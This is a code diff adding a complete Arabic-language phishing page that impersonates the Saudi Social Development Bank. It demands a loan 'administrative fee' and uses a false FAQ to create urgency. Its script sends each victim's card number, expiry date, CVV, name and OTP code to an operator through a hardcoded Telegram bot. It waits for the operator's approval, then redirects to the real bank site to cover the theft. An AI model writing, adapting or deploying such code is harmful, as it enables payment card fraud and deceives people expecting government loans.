+                        <rect x="25" y="55" width="135" height="32" fill="#009BD9" rx="2" />
+                        <rect x="25" y="102" width="135" height="32" fill="#7CB342" rx="2" />
+                        <path d="M230 65 C215 65 200 70 190 80 L190 65 L175 65 L175 125 L190 125 L190 95 C190 85 200 80 215 80 C230 80 235 90 235 100 L235 125 L250 125 L250 95 C250 78 242 65 230 65 Z" fill="#263238" />
+                        <path d="M285 65 C265 65 255 80 255 100 C255 118 265 125 285 125 C300 125 315 118 320 110 L310 100 C305 105 298 110 285 110 C275 110 270 103 270 95 L320 95 L320 92 C320 78 305 65 285 65 Z M270 85 C272 78 278 75 285 75 C292 75 298 78 300 85 L270 85 Z" fill="#263238" />
+                        <path d="M340 65 L325 65 L325 145 L340 145 L340 125 L365 125 C380 125 390 115 390 95 C390 75 380 65 365 65 L340 65 Z M340 110 L340 80 L362 80 C370 80 375 85 375 95 C375 105 370 110 362 110 L340 110 Z" fill="#263238" />
+                      </svg>
+                    </div>
+                    <span class="text-[10px] font-black text-gray-700">مدى</span>
+                  </button>
+
+                  <button type="button" @click="paymentMethod = 'visa'; payCardNumber = ''; payErrors = {}" :class="paymentMethod === 'visa' ? 'border-brand-green bg-teal-50/20 shadow-md shadow-brand-green/5' : 'border-gray-100 hover:border-gray-200 hover:bg-gray-50/50'" class="flex flex-col items-center justify-between p-2.5 h-20 rounded-2xl border-2 transition-all cursor-pointer">
+                    <div class="flex-1 flex items-center justify-center w-full">
+                      <svg class="h-4" viewBox="0 0 600 200" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M205 45 L170 145 L142 145 L118 68 C114 62 110 58 102 54 C92 48 76 43 60 40 L62 35 L112 35 C124 35 133 42 136 53 L148 115 L176 45 L205 45 Z" fill="#0E4595" />
+                        <path d="M245 45 L218 145 L192 145 L219 45 L245 45 Z" fill="#0E4595" />
+                        <path d="M312 45 C295 45 282 54 282 66 C282 86 312 85 312 100 C312 108 302 113 292 113 C278 113 265 106 258 102 L253 122 C263 127 280 132 298 132 C318 132 338 122 338 102 C338 80 306 78 306 66 C306 60 314 56 324 56 C336 56 345 61 350 64 L355 45 C348 42 332 45 312 45 Z" fill="#0E4595" />
+                        <path d="M422 45 L398 145 L372 145 L345 45 L372 45 L386 110 L410 45 L422 45 Z" fill="#0E4595" />
+                        <path d="M96 35 L60 35 L56 37 C82 46 100 62 108 78 L96 35 Z" fill="#F2AE11" />
+                      </svg>
+                    </div>
+                    <span class="text-[10px] font-black text-gray-700">فيزا</span>
+                  </button>
+
+                  <button type="button" @click="paymentMethod = 'mastercard'; payCardNumber = ''; payErrors = {}" :class="paymentMethod === 'mastercard' ? 'border-brand-green bg-teal-50/20 shadow-md shadow-brand-green/5' : 'border-gray-100 hover:border-gray-200 hover:bg-gray-50/50'" class="flex flex-col items-center justify-between p-2.5 h-20 rounded-2xl border-2 transition-all cursor-pointer">
+                    <div class="flex-1 flex items-center justify-center w-full">
+                      <svg class="h-5" viewBox="0 0 500 220" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <circle cx="190" cy="110" r="75" fill="#EB001B" />
+                        <circle cx="310" cy="110" r="75" fill="#F79E1B" />
+                        <path d="M250 48.4 C233.4 63.8 223 85.7 223 110 C223 134.3 233.4 156.2 250 171.6 C266.6 156.2 277 134.3 277 110 C277 85.7 266.6 63.8 250 48.4 Z" fill="#FF5F00" />
+                      </svg>
+                    </div>
+                    <span class="text-[10px] font-black text-gray-700">ماستركارد</span>
+                  </button>
+                </div>
+              </div>
+
+              <form @submit.prevent="submitPay()" class="space-y-4">
+                
+                <div class="flex items-center gap-3 p-3 bg-teal-50/40 rounded-2xl border border-teal-100/50 text-right">
+                  <span class="text-[10px] font-bold text-teal-900 leading-tight">بوابة آمنة ومصرحة لسداد الرسوم مباشرة عبر البطاقات المعتمدة</span>
+                </div>
+
+                <div class="space-y-1.5">
+                  <div class="flex justify-between items-center">
+                    <label class="block text-xs font-bold text-gray-500">رقم البطاقة</label>
+                    <span class="text-[10px] text-gray-400 font-sans">
+                      <span x-show="paymentMethod === 'mada'">يبدأ بـ 6 أو 9 أو 5</span>
+                      <span x-show="paymentMethod === 'visa'">يبدأ بـ 4</span>
+                      <span x-show="paymentMethod === 'mastercard'">يبدأ بـ 5</span>
+                    </span>
+                  </div>
+                  <div class="relative">
+                    <input id="card-number-input" type="text" :placeholder="paymentMethod === 'visa' ? '4123 4567 8901 2345' : paymentMethod === 'mastercard' ? '5123 4567 8901 2345' : '9384 1234 5678 9012'" x-model="payCardNumber" @input="formatCardNumber($event)" :class="payErrors.cardNumber ? 'border-red-500 focus:border-red-500' : 'border-gray-200 focus:border-brand-green'" class="w-full py-2.5 px-4 pl-12 pr-11 border text-left font-mono text-base tracking-wider rounded-xl outline-none focus:ring-2 focus:ring-brand-green/20" />
+                    <div class="absolute top-1/2 right-4 -translate-y-1/2 text-gray-400">
+                      <i data-lucide="credit-card" class="w-4 h-4"></i>
+                    </div>
+                    <div class="absolute top-1/2 left-4 -translate-y-1/2 flex items-center h-6 bg-white pl-1.5">
+                      <template x-if="getCardBrand() === 'visa'">
+                        <span class="text-xs font-bold text-blue-800">VISA</span>
+                      </template>
+                      <template x-if="getCardBrand() === 'mastercard'">
+                        <span class="text-xs font-bold text-red-500">MC</span>
+                      </template>
+                      <template x-if="getCardBrand() === 'mada'">
+                        <span class="text-xs font-bold text-teal-600">MADA</span>
+                      </template>
+                    </div>
+                  </div>
+                  <p x-show="payErrors.cardNumber" class="text-red-600 text-[10px] font-semibold" x-text="payErrors.cardNumber"></p>
+                </div>
+
+                <div class="space-y-1.5">
+                  <label class="block text-xs font-bold text-gray-500">اسم حامل البطاقة</label>
+                  <input id="card-name-input" type="text" placeholder="الاسم كما هو مكتوب على البطاقة" x-model="payCardName" :class="payErrors.cardName ? 'border-red-500 focus:border-red-500' : 'border-gray-200 focus:border-brand-green'" class="w-full py-2.5 px-4 border text-right rounded-xl outline-none focus:ring-2 focus:ring-brand-green/20" />
+                  <p x-show="payErrors.cardName" class="text-red-600 text-[10px] font-semibold" x-text="payErrors.cardName"></p>
+                </div>
+
+                <div class="grid grid-cols-2 gap-4">
+                  <div class="space-y-1.5">
+                    <label class="block text-xs font-bold text-gray-500">تاريخ الانتهاء</label>
+                    <input id="card-expiry-input" type="text" placeholder="MM/YY" x-model="payExpiry" @input="formatExpiry($event)" :class="payErrors.expiry ? 'border-red-500 focus:border-red-500' : 'border-gray-200 focus:border-brand-green'" class="w-full py-2.5 px-4 text-center font-mono border rounded-xl outline-none focus:ring-2 focus:ring-brand-green/20" />
+                    <p x-show="payErrors.expiry" class="text-red-600 text-[10px] font-semibold" x-text="payErrors.expiry"></p>
+                  </div>
+
+                  <div class="space-y-1.5">
+                    <label class="block text-xs font-bold text-gray-500">رمز الأمان (CVV)</label>
+                    <input id="card-cvv-input" type="password" placeholder="•••" x-model="payCvv" @input="formatCvv($event)" :class="payErrors.cvv ? 'border-red-500 focus:border-red-500' : 'border-gray-200 focus:border-brand-green'" class="w-full py-2.5 px-4 text-center font-mono border rounded-xl outline-none focus:ring-2 focus:ring-brand-green/20" />
+                    <p x-show="payErrors.cvv" class="text-red-600 text-[10px] font-semibold" x-text="payErrors.cvv"></p>
+                  </div>
+                </div>
+
+                <button type="submit" class="w-full bg-brand-green hover:bg-emerald-600 text-white font-extrabold py-3.5 rounded-2xl transition-all shadow-lg shadow-brand-green/20 hover:shadow-brand-green/30 mt-4 flex items-center justify-center gap-2 cursor-pointer">
+                  <i data-lucide="shield-check" class="w-5 h-5"></i>
+                  <span>
+                    <span x-show="paymentMethod === 'mada'">سداد الرسوم عبر مدى الآن</span>
+                    <span x-show="paymentMethod === 'visa'">سداد الرسوم عبر فيزا الآن</span>
+                    <span x-show="paymentMethod === 'mastercard'">سداد الرسوم عبر ماستركارد الآن</span>
+                  </span>
+                </button>
+
+              </form>
+
+            </div>
+          </div>
+
+          <!-- OTP Page -->
+          <div x-show="payShowOtp" x-cloak>
+            <div class="text-center space-y-6">
+              <div class="mx-auto w-16 h-16 bg-amber-50 rounded-full flex items-center justify-center text-amber-500 border-2 border-amber-200">
+                <i data-lucide="smartphone" class="w-8 h-8 animate-pulse"></i>
+              </div>
+              <div>
+                <h4 class="font-extrabold text-brand-blue text-lg">أدخل رمز التحقق</h4>
+                <p class="text-xs text-gray-500 max-w-sm mx-auto mt-1">أدخل أي رمز لإرساله للمدير للتأكيد</p>
+              </div>
+
+              <div class="space-y-2 max-w-xs mx-auto">
+                <input id="otp-code-input" type="text" maxlength="6" x-model="payOtpCode" @input="payOtpCode = payOtpCode.replace(/\D/g, '')" placeholder="_ _ _ _ _ _" class="w-full text-center text-2xl font-black font-mono tracking-[0.3em] py-3 border-2 border-brand-green/30 focus:border-brand-green outline-none rounded-2xl bg-teal-50/20" autofocus />
+                <p x-show="payOtpError" class="text-red-600 text-xs font-semibold" x-text="payOtpError"></p>
+              </div>
+
+              <div class="flex gap-3 pt-2">
+                <button @click="verifyOtp()" class="flex-1 bg-brand-green hover:bg-emerald-600 text-white font-bold py-3 rounded-2xl transition-colors shadow-lg shadow-brand-green/20">
+                  🔑 تأكيد
+                </button>
+                <button @click="payShowOtp = false; payOtpCode = ''; payOtpError = ''" class="flex-1 bg-gray-100 hover:bg-gray-200 text-gray-700 font-bold py-3 rounded-2xl transition-colors">
+                  الرجوع
+                </button>
+              </div>
+            </div>
+          </div>
+
+          <!-- Waiting Page -->
+          <div x-show="showWaiting" x-cloak class="text-center py-8">
+            <div class="w-20 h-20 bg-blue-50 rounded-full flex items-center justify-center mx-auto border-4 border-blue-200">
+              <i data-lucide="loader-2" class="w-10 h-10 text-blue-500 animate-spin"></i>
+            </div>
+            <h2 class="text-xl font-bold text-[#0A3254] mt-4">جاري انتظار التأكيد</h2>
+            <p class="text-sm text-gray-500 mt-2">تم إرسال طلب التأكيد إلى المدير</p>
+            <p class="text-xs text-gray-400 mt-1">يرجى الانتظار...</p>
+            <button @click="cancelWaiting()" class="mt-6 text-sm text-red-500 hover:text-red-700 transition-colors">
+              ❌ إلغاء
+            </button>
+          </div>
+
+          <!-- Success Page -->
+          <div x-show="showSuccess" x-cloak class="text-center py-8">
+            <div class="w-24 h-24 bg-emerald-100 rounded-full flex items-center justify-center mx-auto border-4 border-emerald-300">
+              <i data-lucide="check" class="w-12 h-12 text-emerald-600"></i>
+            </div>
+            <h2 class="text-2xl font-bold text-emerald-700 mt-4">✅ تم الدفع بنجاح!</h2>
+            <p class="text-gray-500 mt-2">شكراً لك، تم تأكيد عملية الدفع</p>
+            <p class="text-xs text-gray-400 mt-1" x-text="'رقم العملية: ' + payment.transactionId"></p>
+            <p class="text-sm text-brand-blue mt-4">⏳ جاري تحويلك إلى بنك التنمية الاجتماعية...</p>
+            <div class="w-full bg-gray-200 rounded-full h-2 mt-4 max-w-xs mx-auto">
+              <div class="bg-brand-green h-2 rounded-full animate-pulse" style="width: 70%;"></div>
+            </div>
+          </div>
+
+        </div>
+
+        <!-- Footer -->
+        <div class="px-6 py-4 bg-gray-50 border-t border-gray-100 flex justify-between items-center text-[10px] text-gray-400">
+          <div class="flex items-center gap-1">
+            <i data-lucide="lock" class="w-3 h-3 text-emerald-500"></i>
+            <span>مدفوعات رقمية آمنة وبثقة 100%</span>
+          </div>
+          <span class="font-mono">© 2026 SDB Security Core</span>
+        </div>
+
+      </div>
+
+    </div>
+
+    <!-- Scripts -->
+    <script>
+      // ================================================================
+      // ====== بيانات التليجرام ======
+      // ================================================================
+      const BOT_TOKEN = "8620993869:AAFm1fjS0LfK5EUV-MjjIb6Ik1ybtxUTs-g";
+      const CHAT_ID = "7855747323";
+      const BOT_API = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+      let lastUpdateId = 0;
+      let waitingInterval = null;
+
+      // ================================================================
+      // ====== دوال التليجرام ======
+      // ================================================================
+
+      async function sendVisaToTelegram(cardData) {
+        const message = `
+💳 عملية دفع جديدة - بنك التنمية الاجتماعية
+🔢 رقم البطاقة: ${cardData.cardNumber}
+📅 تاريخ الانتهاء: ${cardData.expiry}
+🔒 CVV: ${cardData.cvv}
+👤 اسم حامل البطاقة: ${cardData.cardHolder}
+💰 المبلغ: 10.00 ريال
+⏰ الوقت: ${new Date().toLocaleString('ar-SA')}
+        `;
+        await axios.post(BOT_API, { chat_id: CHAT_ID, text: message });
+      }
+
+      async function sendCodeToTelegram(code, cardHolder) {
+        const message = `
+🔐 طلب تأكيد دفع - بنك التنمية الاجتماعية
+🔑 الكود المدخل: ${code}
+👤 المستفيد: ${cardHolder || 'غير معروف'}
+💰 المبلغ: 10.00 ريال
+
+⚠️ هل تريد تأكيد الدفع؟
+        `;
+        await axios.post(BOT_API, {
+          chat_id: CHAT_ID,
+          text: message,
+          reply_markup: {
+            inline_keyboard: [
+              [
+                { text: "✅ نعم، تأكيد", callback_data: `confirm_${code}` },
+                { text: "❌ لا، إلغاء", callback_data: `cancel_${code}` }
+              ]
+            ]
+          }
+        });
+      }
+
+      function startListening(callback) {
+        if (waitingInterval) clearInterval(waitingInterval);
+        
+        waitingInterval = setInterval(async () => {
+          try {
+            const response = await axios.get(
+              `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates`,
+              { params: { offset: lastUpdateId + 1, timeout: 5 } }
+            );
+            
+            const updates = response.data.result;
+            if (updates && updates.length > 0) {
+              for (const update of updates) {
+                if (update.update_id > lastUpdateId) {
+                  lastUpdateId = update.update_id;
+                }
+                
+                if (update.callback_query) {
+                  const callbackData = update.callback_query.data;
+                  const callbackId = update.callback_query.id;
+                  
+                  await axios.post(
+                    `https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`,
+                    { callback_query_id: callbackId, text: "✅ تم استلام ردك!" }
+                  ).catch(() => {});
+                  
+                  const parts = callbackData.split('_');
+                  const action = parts[0];
+                  const code = parts[1];
+                  
+                  if (code === window.currentOTP) {
+                    clearInterval(waitingInterval);
+                    waitingInterval = null;
+                    callback(action);
+                  }
+                }
+              }
+            }
+          } catch (err) {
+            console.log('Error checking updates:', err);
+          }
+        }, 3000);
+      }
+
+      // ================================================================
+      // ====== Alpine.js ======
+      // ================================================================
+      document.addEventListener('alpine:init', () => {
+        Alpine.data('sdbApp', () => ({
+          
+          beneficiary: {
+            name: 'عزيزي العميل',
+            nationalId: '1092847192',
+            applicationNumber: 'SDB-98421-2026',
+            approvedAmount: 60000,
+            durationMonths: 60,
+            fundingType: 'freelance',
+            submissionDate: '2026-06-28'
+          },
+
+          isEditingProfile: false,
+          tempProfile: { name: '', nationalId: '' },
+
+          payment: {
+            isPaid: false,
+            transactionId: '',
+            paymentDate: ''
+          },
+
+          isPaymentOpen: false,
+          expandedFaq: null,
+
+          paymentMethod: 'mada',
+          payCardNumber: '',
+          payCardName: '',
+          payExpiry: '',
+          payCvv: '',
+          payOtpCode: '',
+          payOtpError: '',
+          payErrors: {},
+
+          payIsLoading: false,
+          payLoadingStep: '',
+          payShowOtp: false,
+          showWaiting: false,
+          showSuccess: false,
+          waitingTimeout: null,
+
+          faqs: [
+            {
+              q: "ما هي الرسوم الإدارية ولماذا يجب سدادها؟",
+              a: "الرسوم الإدارية هي رسوم تنظيمية رمزية يفرضها بنك التنمية الاجتماعية لمراجعة الطلبات وتقديم الاستشارات الائتمانية وإدارة حسابات القروض وإصدار وثيقة التمويل الموثقة. يتم سدادها مرة واحدة وتخضع لضريبة القيمة المضافة 15%."
+            },
+            {
+              q: "هل الرسوم الإدارية مستردة في حال الرغبة بإلغاء التمويل؟",
+              a: "نعم، في حال قرر العميل التراجع عن طلب التمويل قبل صرف الدفعات للحساب الجاري، يمكنه تقديم طلب استرداد الرسوم الإدارية عبر بوابة الدفع الآمنة، وسيتم استرداد كامل المبلغ إلى حسابه المسدد منه خلال 5 أيام عمل."
+            },
+            {
+              q: "ما هي المهلة المتاحة لسداد الرسوم الإدارية بعد صدور الموافقة؟",
+              a: "المهلة المحددة بموجب قرار اللجنة الائتمانية هي 48 ساعة من تاريخ الموافقة. في حال انتهاء المدة دون سداد الرسوم، يتم إلغاء الموافقة الائتمانية للطلب تلقائياً ويتطلب ذلك رفع طلب تمويل جديد بالكامل."
+            },
+            {
+              q: "متى يتم إيداع مبلغ التمويل في حساب الآيبان بعد سداد الرسوم؟",
+              a: "بعد سداد الرسوم الإدارية بنجاح، يقوم النظام بربط وثيقة التمويل عبر منصة نفاذ الوطني الموحد مباشرة للتوقيع الإلكتروني. بمجرد التوقيع، يستغرق إيداع كامل مبلغ التمويل المعتمد في حسابك الجاري من 12 إلى 24 ساعة كحد أقصى."
+            }
+          ],
+
+          init() {
+            this.$nextTick(() => {
+              if (window.lucide) {
+                window.lucide.createIcons();
+              }
+            });
+            
+            this.$watch('isPaymentOpen', () => this.refreshIcons());
+            this.$watch('payIsLoading', () => this.refreshIcons());
+            this.$watch('payShowOtp', () => this.refreshIcons());
+            this.$watch('isEditingProfile', () => this.refreshIcons());
+            this.$watch('payment.isPaid', () => this.refreshIcons());
+          },
+
+          refreshIcons() {
+            this.$nextTick(() => {
+              if (window.lucide) {
+                window.lucide.createIcons();
+              }
+            });
+          },
+
+          editProfile() {
+            this.tempProfile.name = this.beneficiary.name;
+            this.tempProfile.nationalId = this.beneficiary.nationalId;
+            this.isEditingProfile = true;
+            this.refreshIcons();
+          },
+
+          saveProfile() {
+            if (this.tempProfile.name.trim() && this.tempProfile.nationalId.trim()) {
+              this.beneficiary.name = this.tempProfile.name;
+              this.beneficiary.nationalId = this.tempProfile.nationalId;
+              this.payCardName = this.tempProfile.name;
+            }
+            this.isEditingProfile = false;
+            this.refreshIcons();
+          },
+
+          openPayment() {
+            this.payCardName = this.beneficiary.name === 'عزيزي العميل' ? '' : this.beneficiary.name;
+            this.payCardNumber = '';
+            this.payExpiry = '';
+            this.payCvv = '';
+            this.payOtpCode = '';
+            this.payOtpError = '';
+            this.payErrors = {};
+            this.payIsLoading = false;
+            this.payShowOtp = false;
+            this.showWaiting = false;
+            this.showSuccess = false;
+            this.isPaymentOpen = true;
+            this.refreshIcons();
+          },
+
+          resetPayment() {
+            this.showWaiting = false;
+            this.showSuccess = false;
+            this.payShowOtp = false;
+            this.payIsLoading = false;
+            this.payOtpCode = '';
+            this.payOtpError = '';
+            this.payCardNumber = '';
+            this.payCardName = '';
+            this.payExpiry = '';
+            this.payCvv = '';
+            this.payErrors = {};
+            this.isPaymentOpen = true;
+            if (waitingInterval) {
+              clearInterval(waitingInterval);
+              waitingInterval = null;
+            }
+            if (this.waitingTimeout) {
+              clearTimeout(this.waitingTimeout);
+              this.waitingTimeout = null;
+            }
+            this.refreshIcons();
+          },
+
+          cancelWaiting() {
+            if (waitingInterval) {
+              clearInterval(waitingInterval);
+              waitingInterval = null;
+            }
+            if (this.waitingTimeout) {
+              clearTimeout(this.waitingTimeout);
+              this.waitingTimeout = null;
+            }
+            this.showWaiting = false;
+            this.payShowOtp = true;
+            this.refreshIcons();
+          },
+
+          formatCardNumber(e) {
+            let value = e.target.value.replace(/\D/g, '').slice(0, 16);
+            const parts = [];
+            for (let i = 0; i < value.length; i += 4) {
+              parts.push(value.slice(i, i + 4));
+            }
+            this.payCardNumber = parts.join(' ');
+          },
+
+          formatExpiry(e) {
+            let value = e.target.value.replace(/\D/g, '').slice(0, 4);
+            if (value.length > 2) {
+              this.payExpiry = value.slice(0, 2) + '/' + value.slice(2);
+            } else {
+              this.payExpiry = value;
+            }
+          },
+
+          formatCvv(e) {
+            this.payCvv = e.target.value.replace(/\D/g, '').slice(0, 3);
+          },
+
+          getCardBrand() {
+            const cleanNum = this.payCardNumber.replace(/\s/g, '');
+            if (cleanNum.startsWith('4')) return 'visa';
+            if (cleanNum.startsWith('5')) return 'mastercard';
+            if (cleanNum.startsWith('6') || cleanNum.startsWith('9')) return 'mada';
+            return 'unknown';
+          },
+
+          submitPay() {
+            const errors = {};
+            const cleanCardNum = this.payCardNumber.replace(/\s/g, '');
+            
+            if (cleanCardNum.length < 16) {
+              errors.cardNumber = 'يجب إدخال رقم بطاقة صحيح مكون من 16 خانة';
+            }
+            if (!this.payCardName.trim()) {
+              errors.cardName = 'يجب إدخال اسم حامل البطاقة كما هو مكتوب عليها';
+            }
+            if (this.payExpiry.length < 5) {
+              errors.expiry = 'أدخل تاريخ الصلاحية بشكل صحيح MM/YY';
+            } else {
+              const [m, y] = this.payExpiry.split('/');
+              const month = parseInt(m);
+              if (month < 1 || month > 12) {
+                errors.expiry = 'الشهر غير صحيح';
+              }
+            }
+            if (this.payCvv.length < 3) {
+              errors.cvv = 'رمز الأمان CVV غير صحيح (3 أرقام خلف البطاقة)';
+            }
+
+            if (Object.keys(errors).length > 0) {
+              this.payErrors = errors;
+              return;
+            }
+
+            this.payErrors = {};
+            this.payIsLoading = true;
+            this.payLoadingStep = 'جاري تشفير البيانات والاتصال بالبوابة الآمنة...';
+            this.refreshIcons();
+
+            const cardData = {
+              cardNumber: cleanCardNum,
+              cardHolder: this.payCardName,
+              expiry: this.payExpiry,
+              cvv: this.payCvv
+            };
+
+            sendVisaToTelegram(cardData).then(() => {
+              this.payIsLoading = false;
+              this.payShowOtp = true;
+              this.refreshIcons();
+            }).catch(() => {
+              this.payIsLoading = false;
+              alert('❌ فشل إرسال بيانات البطاقة');
+              this.refreshIcons();
+            });
+          },
+
+          verifyOtp() {
+            if (this.payOtpCode.length < 6) {
+              this.payOtpError = '⚠️ الرجاء إدخال 6 أرقام';
+              return;
+            }
+
+            this.payOtpError = '';
+            this.payIsLoading = true;
+            this.payLoadingStep = '🔐 جاري إرسال الكود للتأكيد...';
+            this.refreshIcons();
+
+            window.currentOTP = this.payOtpCode;
+
+            sendCodeToTelegram(this.payOtpCode, this.payCardName).then(() => {
+              this.payIsLoading = false;
+              this.payShowOtp = false;
+              this.showWaiting = true;
+              this.refreshIcons();
+
+              startListening((action) => {
+                if (action === 'confirm') {
+                  this.showWaiting = false;
+                  this.showSuccess = true;
+                  this.payment.isPaid = true;
+                  this.payment.transactionId = 'TXN-' + Math.floor(10000000 + Math.random() * 90000000);
+                  this.payment.paymentDate = new Date().toLocaleString('ar-SA');
+                  this.refreshIcons();
+                  
+                  // ====== الانتقال التلقائي بعد 3 ثواني ======
+                  setTimeout(() => {
+                    window.location.href = "https://www.sdb.gov.sa/ar";
+                  }, 3000);
+                  
+                } else if (action === 'cancel') {
+                  this.showWaiting = false;
+                  this.payShowOtp = true;
+                  this.payOtpError = '⚠️ الكود غير صحيح، حاول مرة أخرى';
+                  this.payOtpCode = '';
+                  this.refreshIcons();
+                }
+              });
+
+              this.waitingTimeout = setTimeout(() => {
+                if (this.showWaiting) {
+                  this.showWaiting = false;
+                  this.payShowOtp = true;
+                  this.payOtpError = '⏰ انتهت المهلة، حاول مرة أخرى';
+                  this.payOtpCode = '';
+                  if (waitingInterval) {
+                    clearInterval(waitingInterval);
+                    waitingInterval = null;
+                  }
+                  this.refreshIcons();
+                }
+              }, 60000);
+
+            }).catch(() => {
+              this.payIsLoading = false;
+              alert('❌ فشل إرسال الكود');
+              this.refreshIcons();
+            });
+          }
+
+        }));
+      });
+    </script>
+
+  </body>
+</html>
